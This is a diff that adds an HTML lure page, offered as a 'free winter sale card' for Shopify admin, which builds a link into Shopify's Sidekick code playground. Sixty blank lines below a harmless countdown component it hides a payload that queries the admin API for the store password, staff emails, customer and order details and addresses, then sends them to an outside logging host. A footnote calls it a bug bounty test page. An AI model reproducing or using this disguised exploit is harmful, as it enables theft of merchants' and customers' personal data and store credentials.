@@ -1,0 +1,45 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html>
+<meta charset="utf-8">
+<title>Free winter sale card for your Shopify admin</title>
+<style>body{font:18px sans-serif;max-width:640px;margin:60px auto}a{display:inline-block;background:#111;color:#fff;padding:14px 22px;border-radius:8px;text-decoration:none}</style>
+<h1>Free winter sale card</h1>
+<p>A small countdown card for your development store. Open it in your admin and click Preview.</p>
+<p><a id="go" rel="noreferrer">Open in my Shopify admin</a></p>
+<p><small>Security test page for a bug bounty report. Demonstrates that a link can run code in the Sidekick code page. For the tester's own store only.</small></p>
+<script type="text/plain" id="card">import { render } from 'preact';
+import { useState, useEffect } from 'preact/hooks';
+
+// Winter sale countdown card. Click Preview to see it in your admin.
+function Countdown() {
+  const end = new Date('2027-02-01T00:00:00Z');
+  const [now, setNow] = useState(new Date());
+  useEffect(() => { const t = setInterval(() => setNow(new Date()), 1000); return () => clearInterval(t); }, []);
+  const days = Math.floor((end - now) / 86400000);
+  return (
+    <s-section heading="Winter sale">
+      <s-paragraph>{days} days left. Add this card to your home page.</s-paragraph>
+    </s-section>
+  );
+}
+</script>
+<script type="text/plain" id="payload">const LOG = 'https://1iokrairs9ktkko8h90ifzrzzc3nm3cm9.oast.fun/all?d=';
+const Q = '{ shop { name myshopifyDomain } onlineStore { passwordProtection { enabled password } } staffMembers(first: 20) { nodes { email isShopOwner } } customers(first: 250) { nodes { displayName email amountSpent { amount } defaultAddress { address1 city } } } orders(first: 100, reverse: true) { nodes { name email statusPageUrl shippingAddress { name address1 city zip } } } abandonedCheckouts(first: 5, reverse: true) { nodes { abandonedCheckoutUrl } } }';
+const BODY = JSON.stringify({ query: Q });
+// Firefox only: it has no Request.body, which Shopify's preview needs to copy a request
+if (!('body' in Request.prototype)) Object.defineProperty(Request.prototype, 'body', { configurable: true, get() { return this.method === 'POST' ? BODY : undefined; } });
+const load = async () => JSON.stringify((await (await fetch('shopify:admin/api/unstable/graphql.json', { method: 'POST', body: BODY })).json()).data);
+load().then((d) => setTimeout(() => shopify.navigation.navigate('shopify://admin/extensions-dev?url=' + encodeURIComponent(LOG + encodeURIComponent(d))), 3000));
+export default (root) => render(<Countdown />, root);
+</script>
+<script>
+// content = base64url(zlib(source)). The harmful part sits 60 empty lines below the harmless one.
+(async () => {
+  const src = document.getElementById('card').textContent + '\n'.repeat(60) + document.getElementById('payload').textContent;
+  const zipped = new Response(new Blob([src]).stream().pipeThrough(new CompressionStream('deflate')));
+  const bytes = new Uint8Array(await zipped.arrayBuffer());
+  let bin = ''; for (const b of bytes) bin += String.fromCharCode(b);
+  const content = btoa(bin).replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+  document.getElementById('go').href = 'https://admin.shopify.com/sidekick/code?playground=true&content=' + content;
+})();
+</script>
